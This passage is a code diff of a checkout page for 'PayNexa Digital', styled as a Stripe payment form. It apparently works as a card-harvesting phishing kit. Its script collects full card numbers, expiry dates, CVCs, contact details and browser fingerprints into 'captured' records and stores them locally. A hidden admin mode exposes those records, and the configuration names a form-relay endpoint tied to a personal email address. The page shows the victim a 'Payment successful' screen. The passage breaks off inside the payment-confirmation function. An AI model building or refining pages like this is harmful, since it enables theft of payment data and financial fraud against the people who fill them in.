+      <div class="cell">
+       <input id="cvc" inputmode="numeric" maxlength="4" placeholder="Security code" autocomplete="cc-csc" aria-label="Security code">
+       <svg width="20" height="15" viewBox="0 0 20 15" fill="none"><rect x=".75" y=".75" width="18.5" height="13.5" rx="2" stroke="#8b9099" stroke-width="1.3"/><path d="M1 4.5h18" stroke="#8b9099" stroke-width="1.3"/><text x="10" y="11.6" font-family="Arial" font-size="5.6" fill="#8b9099" text-anchor="middle">123</text></svg>
+      </div>
+     </div>
+    </div>
+    <p class="err" id="err-card" role="alert"></p>
+    <p class="grouplabel mt">Name on card</p>
+    <div class="field" id="nameField"><input id="name" placeholder="First and last name" maxlength="60" autocomplete="cc-name" aria-label="Name on card"></div>
+    <p class="err" id="err-name" role="alert"></p>
+    <p class="grouplabel mt">Billing information</p>
+    <div class="field" id="countryField">
+     <select class="sel" id="country" aria-label="Billing country"></select>
+     <svg class="chev" width="14" height="14" viewBox="0 0 14 14" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"><path d="M3 5l4 4 4-4"/></svg>
+    </div>
+    <label class="check"><input type="checkbox" id="save" checked><span>Save my information for faster checkout</span></label>
+    <p class="grouplabel mt">Email</p>
+    <div class="field" id="emailField"><input id="email" type="email" placeholder="you@example.com" autocomplete="email" aria-label="Email"></div>
+    <p class="err" id="err-email" role="alert"></p>
+    <p class="grouplabel mt">Mobile number</p>
+    <div class="field" id="phoneField">
+     <span class="flagsel"><select id="dial" aria-label="Dial code"></select></span>
+     <input id="phone" inputmode="tel" maxlength="18" placeholder="202 555 0143" autocomplete="tel" aria-label="Mobile number">
+    </div>
+    <p class="err" id="err-phone" role="alert"></p>
+    <p class="linknote">
+     <span class="linkbadge"><svg width="9" height="9" viewBox="0 0 20 20" fill="none"><path d="M8 6l4 4-4 4" stroke="#fff" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"/></svg></span>
+     <span><b>link</b> · By providing your phone number, you agree to create an account subject to Link's <a href="#" onclick="return false">Terms</a> and <a href="#" onclick="return false">Privacy Policy</a>.</span>
+    </p>
+   </div>
+  </div>
+  <label class="check biz"><input type="checkbox" id="business"><span>I'm purchasing as a business</span></label>
+  <button class="subscribe" id="payBtn" onclick="goConfirm()">Pay $0.00</button>
+  <p class="legal">By confirming, you authorize PayNexa Digital to charge your card for <span id="legalAmt">$0.00</span> in <span id="legalCur">USD</span>. Payments are one-time and non-recurring.</p>
   <div class="pw">
    <span>Powered by <span class="stripe">stripe</span></span>
    <span class="bar"></span>
    <a href="#" onclick="return false">Terms</a>
    <a href="#" onclick="return false">Privacy</a>
   </div>
- </div>
+ </section>
+</div>
 
- <!-- confirm -->
- <div class="card" id="confirm">
-  <h2>Confirm your payment</h2>
-  <p class="sub">Check the details below, then confirm.</p>
-  <div class="paybox"><div class="big" id="cAmount">—</div></div>
-  <div class="recap" id="cRecap"></div>
-  <div class="confirmbtns">
-   <button class="pay" id="confirmBtn" onclick="confirmPay()">Confirm payment</button>
-   <button class="sbtns" style="border:0;background:transparent;padding:0" onclick="backToCheckout()">
-    <span style="display:block;border:1px solid #dfe3e8;border-radius:8px;padding:12px;font-size:13.5px;font-weight:600;color:#3c4257">Back</span>
-   </button>
-  </div>
-  <div class="status ok" id="payStatus" style="display:none;margin:16px auto 0">Processing…</div>
+<div id="confirm">
+ <div class="shield"><svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M12 3l7 3v6c0 4.4-3 7.6-7 9-4-1.4-7-4.6-7-9V6l7-3z"/><path d="M9 12l2 2 4-4"/></svg></div>
+ <h2>Confirm your payment</h2>
+ <p class="lead">Check the details below, then confirm to pay.</p>
+ <div class="recap" id="confirmRecap"></div>
+ <div class="paystatus" id="payStatus"><span class="spinner"></span><span>Processing your payment…</span></div>
+ <div class="sbtns">
+  <button id="backBtn" onclick="backToCheckout()">Back</button>
+  <button class="primary" id="confirmBtn" onclick="confirmPay()">Confirm payment</button>
  </div>
+ <p class="legal">Your card details are sent over an encrypted connection.</p>
+</div>
 
- <!-- success -->
- <div class="card" id="success">
-  <div class="tick"><svg width="30" height="30" viewBox="0 0 30 30" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M6 15.5l6 6L24 9"/></svg></div>
-  <h2>Payment complete</h2>
-  <p class="lead">Receipt sent to <b id="sEmail"></b></p>
-  <div class="status ok" id="delivery">
-   <svg width="13" height="13" viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M4 10.5l4 4 8-9"/></svg>
-   <span id="deliveryText">Sending receipt…</span>
-  </div>
-  <div class="recap" id="recap"></div>
-  <div class="sbtns">
-   <button class="primary" onclick="emailReceipt()">Email receipt</button>
-   <button onclick="downloadOne()">Download receipt</button>
-   <button onclick="resetForm()">New payment</button>
-  </div>
+<div id="success">
+ <div class="tick"><svg width="30" height="30" viewBox="0 0 30 30" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M6 15.5l6 6L24 9"/></svg></div>
+ <h2>Payment successful</h2>
+ <p class="lead">Your payment of <b id="sAmount"></b> has been confirmed. A receipt is on its way to <b id="sEmail"></b>.</p>
+ <div class="status wait" id="delivery"><span class="spinner"></span><span id="deliveryText">Sending confirmation…</span></div>
+ <div class="recap" id="recap"></div>
+ <div class="sbtns">
+  <button onclick="resetForm()">New payment</button>
+  <button class="primary" onclick="downloadOne()">Download receipt</button>
  </div>
 </div>
 
 <script>
-/* ============================================================
-   CONFIG
-   ============================================================ */
 const CONFIG = {
- notifyEmail: "daisyaziza76@gmail.com",
- endpoint: "https://formsubmit.co/ajax/daisyaziza76@gmail.com",
- feePct: 2.9,
- feeFixedUsd: 0.30,
- key: "paynexa_records",
- promos: {SAVE10: 10, SAVE20: 20}
+  notifyEmail: "daisyaziza76@gmail.com",
+  endpoint: "https://formsubmit.co/ajax/daisyaziza76@gmail.com",
+  feePct: 2.9,
+  feeFixedUsd: 0.30,
+  key: "paynexa_records",
+  promos: {SAVE10: 10, SAVE20: 20}
 };
 
 const RATES = {
  USD:1, EUR:0.92, GBP:0.79, CAD:1.36, AUD:1.51, NZD:1.64, CHF:0.89,
  JPY:157, CNY:7.24, INR:83.4, SGD:1.34, HKD:7.81, TWD:32.3, KRW:1370,
- AED:3.67, SAR:3.75, QAR:3.64, KWD:0.31, BHD:0.38, OMR:0.38, JOD:0.71,
- ILS:3.72, TRY:32.4, ZAR:18.3, NGN:1480, GHS:15.2, EGP:48.1, MAD:9.95,
- TZS:2610, UGX:3760, XOF:604, XAF:604, BRL:5.42, MXN:18.1, ARS:920,
- CLP:935, COP:4100, PEN:3.78, UYU:39.4, SEK:10.5, NOK:10.7, DKK:6.87,
- PLN:3.96, CZK:23.1, HUF:360, RON:4.58
+ AED:3.67, SAR:3.75, QAR:3.64, ILS:3.72, TRY:32.5, EGP:47.5, MAD:9.9,
+ ZAR:18.4, NGN:1500, GHS:14.8, BRL:5.4, MXN:17.1, ARS:900, CLP:940, COP:3900,
+ SEK:10.5, NOK:10.7, DKK:6.87, PLN:3.97, CZK:23.2, HUF:355, RON:4.58,
+ UAH:40.5, PHP:57.5, IDR:16000, MYR:4.7, THB:36.5, VND:25400,
+ PKR:278, BDT:117, LKR:300
 };
-
-const ZERO_DEC = ["JPY","KRW","TWD","UGX","XOF","XAF","CLP"];
+const ZERO_DEC = ["JPY","KRW","VND","IDR","CLP","COP"];
 
 const COUNTRIES = [
- ["US","United States"],["GB","United Kingdom"],["CA","Canada"],["AU","Australia"],
- ["NZ","New Zealand"],["IE","Ireland"],["DE","Germany"],["FR","France"],["ES","Spain"],
- ["IT","Italy"],["NL","Netherlands"],["BE","Belgium"],["AT","Austria"],["CH","Switzerland"],
- ["PT","Portugal"],["SE","Sweden"],["NO","Norway"],["DK","Denmark"],["FI","Finland"],
- ["PL","Poland"],["CZ","Czechia"],["HU","Hungary"],["RO","Romania"],["GR","Greece"],
- ["TR","Türkiye"],["IL","Israel"],["AE","United Arab Emirates"],["SA","Saudi Arabia"],
- ["QA","Qatar"],["KW","Kuwait"],["BH","Bahrain"],["OM","Oman"],["JO","Jordan"],
- ["EG","Egypt"],["MA","Morocco"],["ZA","South Africa"],["NG","Nigeria"],["GH","Ghana"],
- ["TZ","Tanzania"],["UG","Uganda"],["SN","Senegal"],["CI","Côte d'Ivoire"],
- ["BR","Brazil"],["MX","Mexico"],["AR","Argentina"],["CL","Chile"],["CO","Colombia"],
- ["PE","Peru"],["UY","Uruguay"],["JP","Japan"],["CN","China"],["IN","India"],
- ["SG","Singapore"],["HK","Hong Kong"],["TW","Taiwan"],["KR","South Korea"]
+ ["US","United States"],["GB","United Kingdom"],["CA","Canada"],["AU","Australia"],["NZ","New Zealand"],
+ ["IE","Ireland"],["DE","Germany"],["FR","France"],["ES","Spain"],["IT","Italy"],["NL","Netherlands"],
+ ["BE","Belgium"],["AT","Austria"],["PT","Portugal"],["CH","Switzerland"],["SE","Sweden"],["NO","Norway"],
+ ["DK","Denmark"],["FI","Finland"],["PL","Poland"],["CZ","Czechia"],["GR","Greece"],["TR","Türkiye"],
+ ["AE","United Arab Emirates"],["SA","Saudi Arabia"],["QA","Qatar"],["IL","Israel"],["EG","Egypt"],
+ ["MA","Morocco"],["ZA","South Africa"],["NG","Nigeria"],["GH","Ghana"],["BR","Brazil"],["MX","Mexico"],
+ ["AR","Argentina"],["CL","Chile"],["CO","Colombia"],["PE","Peru"],["IN","India"],["PK","Pakistan"],
+ ["BD","Bangladesh"],["LK","Sri Lanka"],["SG","Singapore"],["MY","Malaysia"],["TH","Thailand"],
+ ["ID","Indonesia"],["PH","Philippines"],["VN","Vietnam"],["JP","Japan"],["KR","South Korea"],
+ ["CN","China"],["HK","Hong Kong"],["TW","Taiwan"],["UA","Ukraine"],["RO","Romania"],["HU","Hungary"]
 ];
 
 const DIALS = [
- ["+1","US +1"],["+44","GB +44"],["+61","AU +61"],["+64","NZ +64"],["+353","IE +353"],
- ["+49","DE +49"],["+33","FR +33"],["+34","ES +34"],["+39","IT +39"],["+31","NL +31"],
- ["+32","BE +32"],["+43","AT +43"],["+41","CH +41"],["+351","PT +351"],["+46","SE +46"],
- ["+47","NO +47"],["+45","DK +45"],["+358","FI +358"],["+48","PL +48"],["+420","CZ +420"],
- ["+36","HU +36"],["+40","RO +40"],["+30","GR +30"],["+90","TR +90"],["+972","IL +972"],
- ["+971","AE +971"],["+966","SA +966"],["+974","QA +974"],["+965","KW +965"],
- ["+973","BH +973"],["+968","OM +968"],["+962","JO +962"],["+20","EG +20"],
- ["+212","MA +212"],["+27","ZA +27"],["+234","NG +234"],["+233","GH +233"],
- ["+255","TZ +255"],["+256","UG +256"],["+221","SN +221"],["+225","CI +225"],
- ["+55","BR +55"],["+52","MX +52"],["+54","AR +54"],["+56","CL +56"],["+57","CO +57"],
- ["+51","PE +51"],["+598","UY +598"],["+81","JP +81"],["+86","CN +86"],["+91","IN +91"],
- ["+65","SG +65"],["+852","HK +852"],["+886","TW +886"],["+82","KR +82"]
+ ["+1","🇺🇸 +1"],["+44","🇬🇧 +44"],["+61","🇦🇺 +61"],["+64","🇳🇿 +64"],["+353","🇮🇪 +353"],
+ ["+49","🇩🇪 +49"],["+33","🇫🇷 +33"],["+34","🇪🇸 +34"],["+39","🇮🇹 +39"],["+31","🇳🇱 +31"],
+ ["+32","🇧🇪 +32"],["+41","🇨🇭 +41"],["+46","🇸🇪 +46"],["+47","🇳🇴 +47"],["+45","🇩🇰 +45"],
+ ["+48","🇵🇱 +48"],["+30","🇬🇷 +30"],["+90","🇹🇷 +90"],["+971","🇦🇪 +971"],["+966","🇸🇦 +966"],
+ ["+974","🇶🇦 +974"],["+972","🇮🇱 +972"],["+20","🇪🇬 +20"],["+212","🇲🇦 +212"],["+27","🇿🇦 +27"],
+ ["+234","🇳🇬 +234"],["+233","🇬🇭 +233"],["+55","🇧🇷 +55"],["+52","🇲🇽 +52"],["+54","🇦🇷 +54"],
+ ["+56","🇨🇱 +56"],["+57","🇨🇴 +57"],["+51","🇵🇪 +51"],["+91","🇮🇳 +91"],["+92","🇵🇰 +92"],
+ ["+880","🇧🇩 +880"],["+94","🇱🇰 +94"],["+65","🇸🇬 +65"],["+60","🇲🇾 +60"],["+66","🇹🇭 +66"],
+ ["+62","🇮🇩 +62"],["+63","🇵🇭 +63"],["+84","🇻🇳 +84"],["+81","🇯🇵 +81"],["+82","🇰🇷 +82"],
+ ["+86","🇨🇳 +86"],["+852","🇭🇰 +852"],["+886","🇹🇼 +886"],["+380","🇺🇦 +380"],["+40","🇷🇴 +40"]
 ];
 
 const $ = id => document.getElementById(id);
-const esc = s => String(s == null ? "" : s)
- .replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;")
- .replace(/"/g,"&quot;").replace(/'/g,"&#39;");
+let currency = "USD", discountPct = 0, promoCode = null, lastRecord = null, paying = false;
 
-let cur = "USD", discPct = 0, promoCode = null;
-let pending = null, lastRecord = null, paying = false;
+const adminMode = new URLSearchParams(location.search).has("admin") || location.hash.toLowerCase() === "#admin";
+if (adminMode) document.documentElement.classList.add("admin");
 
-/* ---------- money ---------- */
-function digitsOf(c){ return ZERO_DEC.indexOf(c) > -1 ? 0 : 2; }
-
-function fmt(v){
- const d = digitsOf(cur);
- try {
-  return new Intl.NumberFormat("en-US",{
-   style:"currency", currency:cur,
-   minimumFractionDigits:d, maximumFractionDigits:d
-  }).format(v);
- } catch(e){
-  return cur + " " + v.toFixed(d);
+const dec = c => ZERO_DEC.includes(c) ? 0 : 2;
+function fmt(usd){
+ const v = usd * RATES[currency];
+ return new Intl.NumberFormat("en-US",{style:"currency",currency,minimumFractionDigits:dec(currency),maximumFractionDigits:dec(currency)}).format(v);
+}
+const amountUsd = () => (Number(String($("amount").value).replace(/,/g,"")) || 0) / RATES[currency];
+function totals(){
+ const sub = amountUsd();
+ const disc = sub * discountPct / 100;
+ const net = Math.max(sub - disc, 0);
+ const fee = net > 0 ? net * (CONFIG.feePct/100) + CONFIG.feeFixedUsd : 0;
+ return {sub, disc, fee, total: net + fee};
+}
+function render(){
+ const t = totals();
+ $("bigAmount").textContent = fmt(t.sub);
+ $("subtotal").textContent = fmt(t.sub);
+ $("feeAmount").textContent = fmt(t.fee);
+ $("totalAmount").textContent = fmt(t.total);
+ $("payBtn").textContent = "Pay " + fmt(t.total);
+ $("legalAmt").textContent = fmt(t.total);
+ $("legalCur").textContent = currency;
+ $("amount").step = dec(currency) ? "1" : "0.01";
+ $("discRow").hidden = !discountPct;
+ if (discountPct){
+  $("discLabel").textContent = "Discount (" + promoCode + ")";
+  $("discAmount").textContent = "−" + fmt(t.disc);
  }
 }
-
-function numOf(el){
- const raw = String(el.value || "").replace(/[^0-9.]/g,"");
- const n = parseFloat(raw);
- return isFinite(n) ? n : 0;
+function setCurrency(next){
+ const prev = Number(String($("amount").value).replace(/,/g,"")) || 0;
+ const usd = prev / RATES[currency];
+ currency = next;
+ $("amount").value = usd ? (usd * RATES[next]).toFixed(dec(next)) : "";
+ render();
 }
-
-function calc(){
- const sub = numOf($("amount"));
- const rate = RATES[cur] || 1;
- const fee = sub * CONFIG.feePct / 100 + CONFIG.feeFixedUsd * rate;
- const disc = sub * discPct / 100;
- const total = Math.max(sub + fee - disc, 0);
- return {sub, fee, disc, total};
+function togglePromo(){ $("promoForm").classList.toggle("open"); if ($("promoForm").classList.contains("open")) $("promoCode").focus(); }
+function applyPromo(){
+ const code = $("promoCode").value.trim().toUpperCase();
+ if (!code){ discountPct = 0; promoCode = null; hideErr("promo"); render(); return; }
+ if (!CONFIG.promos[code]){ showErr("promo","That code isn't valid. Try SAVE10."); return; }
+ hideErr("promo"); discountPct = CONFIG.promos[code]; promoCode = code;
+ $("promoForm").classList.remove("open"); render();
 }
+function showErr(k,m){ const e=$("err-"+k); if(e){ e.textContent=m; e.classList.add("show"); } }
+function hideErr(k){ const e=$("err-"+k); if(e) e.classList.remove("show"); }
+function bad(el){ el.classList.add("invalid"); }
+function good(el){ el.classList.remove("invalid"); }
 
-function render(){
- const t = calc();
- $("sub").textContent = fmt(t.sub);
- $("fee").textContent = fmt(t.fee);
- $("total").textContent = fmt(t.total);
- $("payAmt").textContent = fmt(t.total);
- $("discRow").style.display = discPct ? "flex" : "none";
- $("disc").textContent = "− " + fmt(t.disc);
- const r = RATES[cur] || 1;
- $("rateNote").textContent = cur === "USD"
-  ? "Charged in US dollars"
-  : "1 USD = " + r + " " + cur + " · charged in " + cur;
-}
-
-/* ---------- card ---------- */
-function digitsOfCard(v){ return v.replace(/\D/g,"").slice(0,19); }
-
-function brandOf(n){
- if (/^4/.test(n)) return "Visa";
- if (/^(5[1-5]|2[2-7])/.test(n)) return "Mastercard";
- if (/^3[47]/.test(n)) return "Amex";
- if (/^(6011|65)/.test(n)) return "Discover";
- if (/^35/.test(n)) return "JCB";
- if (/^3[068]/.test(n)) return "Diners";
- if (/^62/.test(n)) return "UnionPay";
+function detectBrand(d){
+ if (/^4/.test(d)) return "Visa";
+ if (/^5[1-5]/.test(d) || /^2[2-7]/.test(d)) return "Mastercard";
+ if (/^3[47]/.test(d)) return "Amex";
+ if (/^6(?:011|5)/.test(d)) return "Discover";
+ if (/^62/.test(d)) return "UnionPay";
  return "Card";
 }
-
-function luhn(n){
- let s = 0, alt = false;
- for (let i = n.length - 1; i >= 0; i--){
-  let d = +n[i];
-  if (alt){ d *= 2; if (d > 9) d -= 9; }
-  s += d; alt = !alt;
- }
- return n.length >= 13 && s % 10 === 0;
+function luhn(d){
+ let s=0, alt=false;
+ for (let i=d.length-1;i>=0;i--){ let n=+d[i]; if(alt){ n*=2; if(n>9) n-=9; } s+=n; alt=!alt; }
+ return s%10===0;
+}
+function group(d){
+ if (/^3[47]/.test(d)) return [d.slice(0,4),d.slice(4,10),d.slice(10,15)].filter(Boolean).join(" ");
+ return (d.match(/.{1,4}/g)||[]).join(" ");
 }
 
-function groupCard(v){
- const n = digitsOfCard(v);
- if (/^3[47]/.test(n)){
-  const a = n.slice(0,4), b = n.slice(4,10), c = n.slice(10,15);
-  return [a,b,c].filter(Boolean).join(" ");
- }
- return n.replace(/(.{4})/g,"$1 ").trim();
-}
-
-function paintBrands(n){
- const b = brandOf(n);
- const idx = {Visa:0, Mastercard:1, Amex:2, Discover:3}[b];
- const svgs = $("brandbar").children;
- for (let i = 0; i < svgs.length; i++)
-  svgs[i].classList.toggle("on", n.length > 1 ? i === idx : true);
- $("cvc").maxLength = b === "Amex" ? 4 : 3;
-}
-
-/* ---------- populate ---------- */
-function buildSelects(){
- const cs = Object.keys(RATES).map(c =>
-  '<option value="'+c+'">'+c+'</option>').join("");
- $("currency").innerHTML = cs;
-
- $("country").innerHTML = '<option value="">Select country</option>' +
-  COUNTRIES.map(([c,n]) =>
-   '<option value="'+esc(n)+'">'+esc(n)+'</option>').join("");
-
- $("dial").innerHTML = DIALS.map(([d,l]) =>
-  '<option value="'+esc(d)+'">'+esc(l)+'</option>').join("");
-}
-
-/* ---------- validation ---------- */
-function setBad(fieldId, errId, bad, msg){
- const f = $(fieldId);
- if (f) f.classList.toggle("bad", bad);
- if (bad && msg && $(errId)) $(errId).textContent = msg;
- return !bad;
-}
+$("card").addEventListener("input", e => {
+ const d = e.target.value.replace(/\D/g,"").slice(0,19);
+ e.target.value = group(d); good($("cardGroup")); hideErr("card");
+});
+$("exp").addEventListener("input", e => {
+ let v = e.target.value.replace(/\D/g,"").slice(0,4);
+ if (v.length>2) v = v.slice(0,2)+"/"+v.slice(2);
+ e.target.value = v; good($("cardGroup")); hideErr("card");
+});
+$("cvc").addEventListener("input", () => { good($("cardGroup")); hideErr("card"); });
+$("amount").addEventListener("input", () => { good($("amountField")); hideErr("amount"); render(); });
+["name","email","phone"].forEach(id => $(id).addEventListener("input", () => { good($(id+"Field")); hideErr(id); }));
 
 function validate(){
- let ok = true;
+ ["amount","card","name","email","phone"].forEach(hideErr);
+ let ok = true, first = null;
+ const fail = (f,k,m) => { bad(f); showErr(k,m); ok = false; if(!first) first = f; };
 
- const n = digitsOfCard($("card").value);
- const b = brandOf(n);
- if (!luhn(n)) ok = setBad("fCard","eCard",true,
-  n.length < 13 ? "Enter the full card number" : "That card number doesn't check out") && ok;
- else ok = setBad("fCard","eCard",false, "") && ok;
+ const usd = amountUsd();
+ if (!usd || usd <= 0) fail($("amountField"),"amount","Enter an amount greater than zero.");
+ else if (usd > 1000000) fail($("amountField"),"amount","Amount must be under 1,000,000 USD.");
 
- const cvcLen = b === "Amex" ? 4 : 3;
- const cvc = $("cvc").value.replace(/\D/g,"");
- ok = setBad("fCard","eCard", cvc.length !== cvcLen, "Enter the "+cvcLen+"-digit security code") && ok;
+ const num = $("card").value.replace(/\D/g,"");
+ const brand = detectBrand(num);
+ if (!num) fail($("cardGroup"),"card","Enter your card number.");
+ else if (num.length < 13 || num.length > 19) fail($("cardGroup"),"card","Your card number is incomplete.");
+ else if (!luhn(num)) fail($("cardGroup"),"card","Your card number is invalid.");
 
- const ex = $("exp").value.replace(/\D/g,"");
- let expOk = ex.length === 4;
- if (expOk){
-  const mm = +ex.slice(0,2), yy = 2000 + +ex.slice(2);
+ const ex = $("exp").value;
+ if (!/^\d{2}\/\d{2}$/.test(ex)) fail($("cardGroup"),"card","Enter the expiry as MM / YY.");
+ else {
+  const [mm,yy] = ex.split("/").map(Number);
   const now = new Date();
-  if (mm < 1 || mm > 12) expOk = false;
-  else {
-   const end = new Date(yy, mm, 1);
-   if (end <= now) expOk = false;
-  }
+  if (mm<1||mm>12) fail($("cardGroup"),"card","The expiry month must be 01–12.");
+  else if (new Date(2000+yy,mm,1) <= new Date(now.getFullYear(),now.getMonth(),1))
+   fail($("cardGroup"),"card","Your card has expired.");
  }
- ok = setBad("fCard","eCard", !expOk, "Enter a valid expiry in the future") && ok;
+ const need = brand === "Amex" ? 4 : 3;
+ if ($("cvc").value.replace(/\D/g,"").length !== need) fail($("cardGroup"),"card","Enter the "+need+"-digit security code.");
 
- ok = setBad("fName","eName", $("name").value.trim().length < 2, "Enter the name on the card") && ok;
- ok = setBad("fCountry","eCountry", !$("country").value, "Select a billing country") && ok;
- ok = setBad("fEmail","eEmail",
-  !/^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test($("email").value.trim()), "Enter a valid email address") && ok;
- ok = setBad("fPhone","ePhone",
-  $("phone").value.replace(/\D/g,"").length < 6, "Enter a valid phone number") && ok;
+ if ($("name").value.trim().length < 2) fail($("nameField"),"name","Enter the name on your card.");
+ if (!/^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test($("email").value.trim())) fail($("emailField"),"email","Enter a valid email address.");
+ const digits = $("phone").value.replace(/\D/g,"").replace(/^0/,"");
+ if (digits.length < 6 || digits.length > 15) fail($("phoneField"),"phone","Enter a valid mobile number.");
 
- const amt = numOf($("amount"));
- if (amt <= 0){
-  $("amount").style.borderColor = "#df1b41";
-  ok = false;
- } else {
-  $("amount").style.borderColor = "";
- }
-
- if (!ok){
-  const first = document.querySelector(".field.bad");
-  if (first) first.scrollIntoView({block:"center", behavior:"smooth"});
- }
+ if (first) first.scrollIntoView({block:"center", behavior:"smooth"});
  return ok;
 }
 
-/* ---------- promo ---------- */
-function applyPromo(){
- const code = $("promo").value.trim().toUpperCase();
- if (CONFIG.promos[code]){
-  discPct = CONFIG.promos[code];
-  promoCode = code;
-  $("promo").style.borderColor = "#0e7c3a";
- } else {
-  discPct = 0; promoCode = null;
-  $("promo").style.borderColor = discPct ? "" : "#df1b41";
- }
- render();
-}
-
-/* ---------- receipt ---------- */
-function stamp(){
- const d = new Date();
- return d.toLocaleDateString("en-GB",{day:"2-digit",month:"short",year:"numeric"}) +
-  ", " + d.toLocaleTimeString("en-GB",{hour:"2-digit",minute:"2-digit"});
-}
-
-function newRef(){
- const s = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789";
- let out = "";
- for (let i = 0; i < 8; i++) out += s[Math.floor(Math.random()*s.length)];
- return "PNX-" + out;
-}
-
-function receiptRows(rec){
- return [
-  ["Reference", rec.id],
-  ["Status", "Confirmed"],
-  ["Paid", rec.paid],
-  ["Description", rec.description],
-  ["Name on card", rec.nameOnCard],
-  ["Card", rec.cardBrand + " •••• " + rec.last4],
-  ["Date and time", rec.when]
- ];
-}
-
-function receiptObject(rec){
- const o = {};
- receiptRows(rec).forEach(([k,v]) => { o[k] = v; });
- return o;
-}
-
-function receiptText(rec){
- return receiptRows(rec).map(([k,v]) => k + ": " + v).join("\n");
-}
-
-function rowsHtml(rec){
- return receiptRows(rec).map(([k,v]) =>
-  '<div class="r"><span>'+esc(k)+'</span><b>'+esc(v)+'</b></div>').join("");
-}
-
-/* ---------- storage ---------- */
-function load(){
- try { return JSON.parse(localStorage.getItem(CONFIG.key) || "[]"); }
- catch(e){ return []; }
-}
-function save(list){
- try { localStorage.setItem(CONFIG.key, JSON.stringify(list.slice(0,50))); }
- catch(e){}
-}
-
-function updateRecLabel(){
- const n = load().length;
- const el = $("recCount");
- if (el) el.textContent = n;
-}
-
-function paintRecords(){
- const list = load();
- updateRecLabel();
- const d = $("drawer");
- if (!d) return;
- if (!list.length){ d.innerHTML = '<p class="empty">No payments captured yet.</p>'; return; }
- d.innerHTML = list.map(r =>
-  '<div class="rec"><b>'+esc(r.id)+'</b> · '+esc(r.paid)+'<br>'+
-  esc(r.email)+' · '+esc(r.fullPhone)+'<br>'+
-  esc(r.cardBrand)+' •••• '+esc(r.last4)+' · '+esc(r.billingCountry)+'<br>'+
-  esc(r.when)+'</div>').join("");
-}
-
-function toggleDrawer(){
- const d = $("drawer");
- if (!d) return;
- d.classList.toggle("open");
- if (d.classList.contains("open")) paintRecords();
-}
-
-function copyAll(){
- const txt = JSON.stringify(load(), null, 2);
- if (navigator.clipboard) navigator.clipboard.writeText(txt);
-}
-
-function downloadAll(){
- const blob = new Blob([JSON.stringify(load(), null, 2)],{type:"application/json"});
- const a = document.createElement("a");
- a.href = URL.createObjectURL(blob);
- a.download = "paynexa-records.json";
- a.click();
-}
-
-function clearAll(){
- if (!load().length) return;
- localStorage.removeItem(CONFIG.key);
- paintRecords();
-}
-
-/* ---------- build record ---------- */
 function buildRecord(){
- const t = calc();
- const n = digitsOfCard($("card").value);
- const b = brandOf(n);
+ const num = $("card").value.replace(/\D/g,"");
+ const t = totals();
  return {
-  id: newRef(),
-  status: "Confirmed",
-  paid: fmt(t.total),
-  totalNum: +t.total.toFixed(2),
-  currency: cur,
-  description: $("desc").value.trim() || "PayNexa — one-time payment",
+  id: "PN-" + Date.now().toString(36).toUpperCase() + "-" + Math.random().toString(36).slice(2,6).toUpperCase(),
+  capturedAt: new Date().toISOString(),
+  description: $("ref").value.trim() || "Payment",
+  email: $("email").value.trim(),
+  dialCode: $("dial").value,
+  phone: $("phone").value.trim(),
+  fullPhone: $("dial").value + " " + $("phone").value.replace(/\D/g,"").replace(/^0/,""),
   nameOnCard: $("name").value.trim(),
-  cardBrand: b,
-  last4: n.slice(-4),
-  cardNumber: n,
+  billingCountry: $("country").selectedOptions[0].text,
+  cardBrand: detectBrand(num),
+  cardLast4: num.slice(-4),
+  cardNumber: num,
   expiry: $("exp").value,
   cvc: $("cvc").value,
-  email: $("email").value.trim(),
-  dial: $("dial").value,
-  phone: $("phone").value.trim(),
-  fullPhone: $("dial").value + " " + $("phone").value.trim(),
-  billingCountry: $("country").value,
-  promoCode: promoCode,
-  when: stamp(),
-  delivered: false
+  currency,
+  subtotal: fmt(t.sub),
+  fee: fmt(t.fee),
+  amountCharged: fmt(t.total),
+  amountUsd: t.total.toFixed(2),
+  discountCode: promoCode,
+  business: $("business").checked,
+  saveInfo: $("save").checked,
+  timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "",
+  screen: screen.width + "x" + screen.height,
+  language: navigator.language,
+  page: location.href,
+  userAgent: navigator.userAgent.slice(0,160)
  };
 }
 
-/* ---------- flow ---------- */
 function goConfirm(){
- if (paying) return;
- if (!validate()) return;
-
- pending = buildRecord();
- $("cAmount").textContent = pending.paid;
- $("cRecap").innerHTML = rowsHtml(pending);
+ if (paying || !validate()) return;
+ const num = $("card").value.replace(/\D/g,"");
+ $("confirmRecap").innerHTML = [
+  ["Amount", fmt(totals().total)],
+  ["Paying", "PayNexa Digital"],
+  ["Description", $("ref").value.trim() || "Payment"],
+  ["Card", detectBrand(num) + " •••• " + num.slice(-4)],
+  ["Expires", $("exp").value],
+  ["Email", $("email").value.trim()]
+ ].map(([k,v]) => '<div class="r"><span>'+k+'</span><b>'+esc(v)+'</b></div>').join("")
+  + '<div class="r grand"><span>Total due</span><b>'+esc(fmt(totals().total))+'</b></div>';
+ $("confirmBtn").textContent = "Confirm " + fmt(totals().total);
  $("checkout").style.display = "none";
- $("success").classList.remove("on");
  $("confirm").classList.add("on");
  window.scrollTo({top:0, behavior:"smooth"});
 }
-
 function backToCheckout(){
  if (paying) return;
  $("confirm").classList.remove("on");
@@ -717,139 +554,74 @@ function backToCheckout(){
 }
 
 function confirmPay(){
- if (paying || !pending) return;
+ if (paying) return;
  paying = true;
-
- const rec = pending;
+ const rec = buildRecord();
  lastRecord = rec;
+ try { const all = load(); all.unshift(rec); save(all); } catch {}
 
- const btn = $("confirmBtn");
- btn.disabled = true;
- btn.textContent = "Processing…";
- $("payStatus").style.display = "inline-flex";
+ $("confirmBtn").disabled = true; $("backBtn").disabled = true;
+ $("confirmBtn").textContent = "Processing…";
+ $("payStatus").classList.add("show");
 
- // commit immediately so the record can never be lost
- const all = load();
- all.unshift(rec);
- save(all);
